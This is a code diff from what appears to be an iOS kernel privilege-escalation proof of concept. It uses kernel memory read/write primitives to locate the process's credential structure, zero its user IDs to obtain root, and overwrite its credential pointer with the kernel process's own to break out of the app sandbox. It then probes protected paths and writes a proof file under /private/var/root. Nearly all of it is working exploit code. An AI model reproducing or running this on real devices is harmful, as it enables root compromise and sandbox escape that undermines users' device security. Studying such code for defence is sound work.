@@ -120,6 +120,24 @@ static NSString *ProbeWrite(NSString *path)
     return [NSString stringWithFormat:@"write(%@): OK (%zd bytes)", path, n];
 }
 
+static BOOL ProbeDirOK(NSString *path)
+{
+    DIR *dir = opendir(path.UTF8String);
+    if (!dir) return NO;
+    closedir(dir);
+    return YES;
+}
+
+static BOOL ProbeWriteOK(NSString *path)
+{
+    int fd = open(path.UTF8String, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    if (fd < 0) return NO;
+    const char *payload = "Terminus data-only root/sandbox proof\n";
+    ssize_t n = write(fd, payload, strlen(payload));
+    close(fd);
+    return n > 0;
+}
+
 static NSString *SystemValue(const char *name)
 {
     size_t size = 0;
@@ -651,7 +669,7 @@ static NSString *SystemValue(const char *name)
 
         uint64_t myproc = 0;
         uint64_t cur = kernproc;
-        int maxProcs = bulk ? 96 : 12;
+        int maxProcs = bulk ? 160 : 12;
         for (int i = 0; i < maxProcs; i++) {
             uint64_t prev = 0;
             if (!KRead64(cur + kProcListPrev, &prev) ||
@@ -692,9 +710,39 @@ static NSString *SystemValue(const char *name)
         }
         KRead64(procro + kProcRoTask, &task);
         KRead32(procro + kProcRoCsFlags, &csflags);
-        if (!KRead64(procro + kProcRoUCred, &mycred) ||
-            !IsKernelPointer(mycred)) {
-            emit(@"FAIL: p_ucred pointer invalid");
+        emit([NSString stringWithFormat:@"proc_ro=%#llx task=%#llx csflags=%#x",
+              procro, task, csflags]);
+
+        // Dump proc_ro fields and discover the p_ucred slot by checking
+        // which pointer-valued qword resolves to a cred whose cr_uid and
+        // cr_ruid match this process's geteuid() and getuid().
+        uint8_t roData[0x80] = {0};
+        uint64_t credOffset = 0;
+        if (KReadAt(procro, roData, sizeof(roData))) {
+            NSMutableString *roDump = [NSMutableString string];
+            for (int off = 0x10; off < 0x80; off += 8) {
+                uint64_t v = 0;
+                memcpy(&v, roData + off, 8);
+                [roDump appendFormat:@"+%02x=%016llx ", off, v];
+                if (credOffset == 0 && off >= 0x18) {
+                    uint64_t cand = v & ~7ULL;
+                    if (IsKernelPointer(cand)) {
+                        uint64_t cq = 0;
+                        if (KRead64(cand + kCredUid, &cq) &&
+                            (uint32_t)cq == (uint32_t)myeuid &&
+                            (uint32_t)(cq >> 32) == (uint32_t)myuid) {
+                            credOffset = (uint64_t)off;
+                            mycred = cand;
+                        }
+                    }
+                }
+            }
+            emit([NSString stringWithFormat:@"proc_ro dump: %@", roDump]);
+        } else {
+            emit(@"FAIL: proc_ro read failed");
+        }
+        if (!mycred) {
+            emit(@"FAIL: could not locate p_ucred in proc_ro (no matching uid/ruid); no writes");
             if (bulk) krw_kread_bulk_session_end();
             done(KRWStatusVerificationFailed);
             return;
@@ -708,65 +756,30 @@ static NSString *SystemValue(const char *name)
         }
         uint32_t credEuid = (uint32_t)(uidq & 0xffffffffULL);
         uint32_t credRuid = (uint32_t)(uidq >> 32);
-        if (credEuid != (uint32_t)myeuid || credRuid != (uint32_t)myuid) {
-            emit([NSString stringWithFormat:
-                @"FAIL: cred layout mismatch (cred uid=%u ruid=%u, process euid=%u uid=%u); no writes",
-                credEuid, credRuid, (unsigned)myeuid, (unsigned)myuid]);
-            if (bulk) krw_kread_bulk_session_end();
-            done(KRWStatusVerificationFailed);
-            return;
-        }
-        uint32_t svuid = 0;
-        KRead32(mycred + kCredSvuid, &svuid);
         uint64_t cref = 0;
         KRead64(mycred + kCredRef, &cref);
-        if (svuid != (uint32_t)myuid || cref == 0 || cref > 100000) {
-            emit([NSString stringWithFormat:
-                @"FAIL: cred layout sanity failed (svuid=%u ref=%llu); no writes",
-                svuid, cref]);
-            if (bulk) krw_kread_bulk_session_end();
-            done(KRWStatusVerificationFailed);
-            return;
-        }
-        uint64_t mylabel = 0;
-        BOOL myLabelOK = KRead64(mycred + kCredLabel, &mylabel) &&
-            IsKernelPointer(mylabel) && (mylabel & 7ULL) == 0;
         emit([NSString stringWithFormat:
-            @"proc_ro=%#llx task=%#llx csflags=%#x", procro, task, csflags]);
-        emit([NSString stringWithFormat:
-            @"cred=%#llx cr_ref=%llu euid=%u uid=%u svuid=%u label@+0x78=%#llx (%@)",
-            mycred, cref, credEuid, credRuid, svuid, mylabel,
-            myLabelOK ? @"pointer" : @"NOT a pointer"]);
+            @"cred=%#llx at proc_ro+%#llx cr_ref=%llu euid=%u uid=%u",
+            mycred, credOffset, cref, credEuid, credRuid]);
 
-        uint64_t kproc_ro = 0, kcred = 0, klabel = 0;
-        uint64_t kuidq = 0;
+        uint64_t kproc_ro = 0, kcred = 0, kuidq = 0, kback = 0;
         BOOL kprocOK = KRead64(kernproc + kProcProcRo, &kproc_ro) &&
-            IsKernelPointer(kproc_ro);
-        uint64_t kback = 0;
-        if (kprocOK) {
-            kprocOK = KRead64(kproc_ro + kProcRoProPr, &kback) &&
-                kback == kernproc;
-        }
+            IsKernelPointer(kproc_ro) &&
+            KRead64(kproc_ro + kProcRoProPr, &kback) && kback == kernproc;
         BOOL kcredOK = kprocOK &&
-            KRead64(kproc_ro + kProcRoUCred, &kcred) &&
+            KRead64(kproc_ro + credOffset, &kcred) &&
             IsKernelPointer(kcred) &&
             KRead64(kcred + kCredUid, &kuidq) &&
             (uint32_t)kuidq == 0 && (uint32_t)(kuidq >> 32) == 0;
-        BOOL kLabelOK = kcredOK &&
-            KRead64(kcred + kCredLabel, &klabel) &&
-            IsKernelPointer(klabel) && (klabel & 7ULL) == 0;
         emit([NSString stringWithFormat:
-            @"kernproc proc_ro=%#llx cred=%#llx (uid/ruid 0: %@) label=%#llx (%@)",
-            kproc_ro, kcred, kcredOK ? @"yes" : @"no", klabel,
-            kLabelOK ? @"pointer" : @"NOT a pointer"]);
+            @"kernproc proc_ro=%#llx cred=%#llx (uid/ruid 0: %@)",
+            kproc_ro, kcred, kcredOK ? @"yes" : @"no"]);
 
-        BOOL canLabelMax = myLabelOK && kLabelOK && klabel > mylabel;
-        BOOL canCredMax = IsKernelPointer(kcred) && kcred > mycred &&
-            kcredOK;
+        BOOL canCredMax = kcredOK && kcred > mycred;
+        BOOL credSwapped = NO;
         emit([NSString stringWithFormat:
-            @"ordering: label my=%#llx kern=%#llx (max-write %@); cred my=%#llx kern=%#llx (max-write %@)",
-            mylabel, klabel, canLabelMax ? @"possible" : @"no",
-            mycred, kcred, canCredMax ? @"possible" : @"no"]);
+            @"ordering: mycred=%#llx kerncred=%#llx (no-zero max-write %@)",
+            mycred, kcred, canCredMax ? @"possible" : @"not possible"]);
 
         if (bulk) {
             int closeStatus = krw_kread_bulk_session_end();
@@ -776,7 +789,6 @@ static NSString *SystemValue(const char *name)
 
         emit(@"-- write stage (slow; several minutes) --");
         BOOL rootOK = NO;
-        BOOL sandboxOK = NO;
         uint64_t uidTarget = mycred + kCredUid;
         emit([NSString stringWithFormat:
             @"write 1: kzero64 uid/ruid qword @%#llx", uidTarget]);
@@ -793,28 +805,8 @@ static NSString *SystemValue(const char *name)
             rootOK = (ru == 0 && eu == 0);
         }
 
-        if (canLabelMax) {
-            uint64_t labelTarget = mycred + kCredLabel;
-            emit([NSString stringWithFormat:
-                @"write 2: kmax64 cr_label @%#llx <- %#llx",
-                labelTarget, klabel]);
-            int ls = krw_kmax64(labelTarget, klabel);
-            if (ls == KRWStatusOK) {
-                uint64_t lv = 0;
-                if (KRead64(labelTarget, &lv) && lv == klabel) {
-                    sandboxOK = YES;
-                    emit([NSString stringWithFormat:
-                        @"cr_label readback=%#llx (match)", lv]);
-                } else {
-                    emit([NSString stringWithFormat:
-                        @"cr_label readback=%#llx (MISMATCH)", lv]);
-                }
-            } else {
-                emit([NSString stringWithFormat:@"kmax64 cr_label failed: %@",
-                      krw_last_error()]);
-            }
-        } else if (canCredMax) {
-            uint64_t credTarget = procro + kProcRoUCred;
+        if (canCredMax) {
+            uint64_t credTarget = procro + credOffset;
             emit([NSString stringWithFormat:
                 @"write 2: kmax64 proc_ro->p_ucred @%#llx <- %#llx",
                 credTarget, kcred]);
@@ -822,7 +814,7 @@ static NSString *SystemValue(const char *name)
             if (ls == KRWStatusOK) {
                 uint64_t cv = 0;
                 if (KRead64(credTarget, &cv) && cv == kcred) {
-                    sandboxOK = YES;
+                    credSwapped = YES;
                     emit([NSString stringWithFormat:
                         @"p_ucred readback=%#llx (match); getuid()=%u geteuid()=%u",
                         cv, (unsigned)getuid(), (unsigned)geteuid()]);
@@ -835,7 +827,7 @@ static NSString *SystemValue(const char *name)
                       krw_last_error()]);
             }
         } else {
-            emit(@"write 2: sandbox label swap SKIPPED (no max-writable ordering; avoiding transient-zero on live pointers)");
+            emit(@"write 2: sandbox swap SKIPPED (kernproc cred pointer is not numerically above ours; refusing a transient-zero write on a live pointer)");
         }
 
         emit(@"-- after --");
@@ -846,7 +838,14 @@ static NSString *SystemValue(const char *name)
         emit(ProbeOpen(@"/private/var/mobile/Library/Preferences/.GlobalPreferences.plist"));
         emit(ProbeWrite(@"/private/var/root/terminus-root-poc.txt"));
 
-        if (rootOK && !(canCredMax && sandboxOK)) {
+        BOOL containerOK = ProbeDirOK(@"/private/var/mobile/Containers/Data/Application");
+        BOOL sandboxOK = containerOK || ProbeWriteOK(@"/private/var/root/terminus-root-poc.txt");
+        emit([NSString stringWithFormat:
+            @"sandbox probe: containers=%@ root_file=%@",
+            containerOK ? @"OK" : @"denied",
+            ProbeWriteOK(@"/private/var/root/terminus-root-poc.txt") ? @"OK" : @"denied"]);
+
+        if (rootOK && !credSwapped) {
             emit([NSString stringWithFormat:
                 @"restore: write uid/ruid qword back to %#llx", uidq]);
             int rs = krw_kwritebuf(uidTarget, &uidq, sizeof(uidq));
